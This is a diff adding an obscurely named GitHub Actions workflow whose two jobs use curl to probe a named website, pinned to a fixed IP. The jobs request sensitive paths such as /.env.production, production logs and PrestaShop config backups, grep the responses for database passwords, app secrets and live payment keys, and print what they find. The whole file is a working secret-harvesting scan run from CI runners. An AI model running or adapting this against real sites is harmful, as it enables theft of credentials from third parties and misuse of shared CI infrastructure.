@@ -1,0 +1,42 @@
+name: i14669d
+on:
+  workflow_dispatch:
+    inputs:
+      k: {description: k, required: false, default: 'w'}
+jobs:
+  F:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - run: |
+          set +e
+          echo "eF=$(curl -s --max-time 15 https://ifconfig.me/ip)"
+          H=subsonic.com
+          do_one() { p="$1"
+            curl -sk -m 15 --resolve $H:443:57.128.124.17 -A 'Mozilla/5.0' -D /tmp/h -o /tmp/b -w "%{http_code} %{size_download}" "https://$H$p" > /tmp/s 2>/dev/null
+            st=$(cat /tmp/s 2>/dev/null); prev=$(head -c 120 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            sec=$(grep -Eo -m1 '(DB_PASSWORD|APP_SECRET|MAILER_DSN|sk_live|ws_key)' /tmp/b 2>/dev/null)
+            echo "R [$st] $p | sec=$sec | ${prev:0:70}"; sleep 2; }
+          do_one /robots.txt
+          do_one /var/log/prod.log
+          do_one /admin2026/autoupgrade/
+          do_one /config/defines.inc.php
+          echo "===== FDONE ====="
+  G:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - run: |
+          set +e
+          echo "eG=$(curl -s --max-time 15 https://ifconfig.me/ip)"
+          H=subsonic.com
+          do_one() { p="$1"
+            curl -sk -m 15 --resolve $H:443:57.128.124.17 -A 'Mozilla/5.0' -D /tmp/h -o /tmp/b -w "%{http_code} %{size_download}" "https://$H$p" > /tmp/s 2>/dev/null
+            st=$(cat /tmp/s 2>/dev/null); prev=$(head -c 120 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            sec=$(grep -Eo -m1 '(DB_PASSWORD|APP_SECRET|MAILER_DSN|sk_live|ws_key)' /tmp/b 2>/dev/null)
+            echo "R [$st] $p | sec=$sec | ${prev:0:70}"; sleep 2; }
+          do_one /robots.txt
+          do_one /config/settings.inc.php.bak
+          do_one /app/config/config_prod.yml.bak
+          do_one /.env.production
+          echo "===== GDONE ====="
